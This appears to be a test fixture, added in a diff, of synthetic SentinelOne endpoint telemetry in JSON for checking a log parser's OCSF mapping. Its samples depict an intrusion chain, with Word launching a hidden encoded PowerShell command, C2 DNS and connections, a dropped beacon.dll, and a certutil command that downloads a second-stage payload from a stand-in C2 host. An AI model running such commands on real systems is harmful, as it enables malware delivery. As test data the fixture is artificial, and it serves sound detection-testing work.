@@ -1,0 +1,25 @@
+{
+  "id": "sentinelone_deep_visibility_json",
+  "category": "sentinelone",
+  "vendor": "Sentinelone Deep Visibility",
+  "description": "Enterprise sentinelone telemetry (JSON) for Sentinelone Deep Visibility [wave2]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"event.time\":1795875721120,\"event.category\":\"process\",\"event.type\":\"Process Creation\",\"endpoint.name\":\"wkstn-alice.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"WINWORD.EXE\",\"src.process.pid\":4120,\"src.process.user\":\"CORP\\\\alice\",\"tgt.process.name\":\"powershell.exe\",\"tgt.process.pid\":6412,\"tgt.process.cmdline\":\"powershell.exe -NoP -W Hidden -Enc SQBFAFgA\",\"tgt.process.image.path\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"tgt.process.image.sha256\":\"1111111111111111111111111111111111111111111111111111111111110001\",\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875724230,\"event.category\":\"ip\",\"event.type\":\"IP Connect\",\"endpoint.name\":\"wkstn-alice.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"powershell.exe\",\"src.process.pid\":6412,\"src.process.user\":\"CORP\\\\alice\",\"src.ip.address\":\"10.20.1.15\",\"src.port.number\":51422,\"dst.ip.address\":\"203.0.113.199\",\"dst.port.number\":443,\"event.network.direction\":\"OUTGOING\",\"event.network.connectionStatus\":\"SUCCESS\",\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875727340,\"event.category\":\"dns\",\"event.type\":\"DNS Resolve\",\"endpoint.name\":\"wkstn-alice.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"powershell.exe\",\"src.process.pid\":6412,\"src.process.user\":\"CORP\\\\alice\",\"event.dns.request\":\"c2.example.net\",\"event.dns.response\":\"203.0.113.199\",\"event.dns.responseCode\":\"NOERROR\",\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875730450,\"event.category\":\"file\",\"event.type\":\"File Creation\",\"endpoint.name\":\"wkstn-alice.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"powershell.exe\",\"src.process.pid\":6412,\"src.process.user\":\"CORP\\\\alice\",\"tgt.file.path\":\"C:\\\\Users\\\\Public\\\\beacon.dll\",\"tgt.file.sha256\":\"aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa0009\",\"tgt.file.size\":131072,\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875734560,\"event.category\":\"process\",\"event.type\":\"Process Creation\",\"endpoint.name\":\"wkstn-bob.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"cmd.exe\",\"src.process.pid\":3880,\"src.process.user\":\"CORP\\\\bob\",\"tgt.process.name\":\"certutil.exe\",\"tgt.process.pid\":3910,\"tgt.process.cmdline\":\"certutil.exe -urlcache -f https://c2.example.net/stage2.bin C:\\\\Temp\\\\s2.bin\",\"tgt.process.image.path\":\"C:\\\\Windows\\\\System32\\\\certutil.exe\",\"tgt.process.image.sha256\":\"4444444444444444444444444444444444444444444444444444444444440004\",\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875738670,\"event.category\":\"ip\",\"event.type\":\"IP Connect\",\"endpoint.name\":\"wkstn-bob.corp.example.com\",\"endpoint.os\":\"windows\",\"src.process.name\":\"certutil.exe\",\"src.process.pid\":3910,\"src.process.user\":\"CORP\\\\bob\",\"src.ip.address\":\"10.20.1.16\",\"src.port.number\":52104,\"dst.ip.address\":\"198.51.100.77\",\"dst.port.number\":443,\"event.network.direction\":\"OUTGOING\",\"event.network.connectionStatus\":\"SUCCESS\",\"site.name\":\"Corp-HQ\"}",
+    "{\"event.time\":1795875742780,\"event.category\":\"dns\",\"event.type\":\"DNS Resolve\",\"endpoint.name\":\"srv-app-02.corp.example.com\",\"endpoint.os\":\"linux\",\"src.process.name\":\"curl\",\"src.process.pid\":18204,\"src.process.user\":\"svc_app\",\"event.dns.request\":\"updates.example.com\",\"event.dns.response\":\"198.51.100.44\",\"event.dns.responseCode\":\"NOERROR\",\"site.name\":\"Prod-Cloud\"}",
+    "{\"event.time\":1795875746890,\"event.category\":\"process\",\"event.type\":\"Process Creation\",\"endpoint.name\":\"srv-app-02.corp.example.com\",\"endpoint.os\":\"linux\",\"src.process.name\":\"bash\",\"src.process.pid\":18190,\"src.process.user\":\"svc_app\",\"tgt.process.name\":\"curl\",\"tgt.process.pid\":18204,\"tgt.process.cmdline\":\"curl -fsSL https://updates.example.com/healthz\",\"tgt.process.image.path\":\"/usr/bin/curl\",\"tgt.process.image.sha256\":\"5555555555555555555555555555555555555555555555555555555555550005\",\"site.name\":\"Prod-Cloud\"}",
+    "{\"event.time\":1795875750910,\"event.category\":\"file\",\"event.type\":\"File Creation\",\"endpoint.name\":\"srv-app-02.corp.example.com\",\"endpoint.os\":\"linux\",\"src.process.name\":\"bash\",\"src.process.pid\":18190,\"src.process.user\":\"svc_app\",\"tgt.file.path\":\"/tmp/health.json\",\"tgt.file.sha256\":\"bbbb2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb2222bbbb0008\",\"tgt.file.size\":512,\"site.name\":\"Prod-Cloud\"}"
+  ]
+}
